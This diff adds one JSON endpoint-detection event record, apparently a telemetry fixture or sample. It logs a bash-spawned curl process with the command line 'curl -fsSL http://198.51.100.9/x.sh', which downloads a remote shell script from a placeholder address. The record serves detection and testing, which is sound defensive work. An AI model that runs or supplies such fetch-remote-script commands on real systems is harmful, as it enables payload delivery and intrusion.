@@ -1,0 +1,16 @@
+{
+  "schema": "ori-ecs/v1",
+  "seq": 918275,
+  "category": "edr",
+  "module": "edr.process",
+  "source": "local_proc",
+  "action": "process_start",
+  "severity": 4,
+  "user": {"uid": 1001},
+  "process": {
+    "pid": 4821, "ppid": 1, "name": "curl",
+    "cmdline": "curl -fsSL http://198.51.100.9/x.sh",
+    "exe": "/usr/bin/curl", "sha256": null, "parent_name": "bash"
+  },
+  "labels": {"collector": "edr", "signal": "process"}
+}
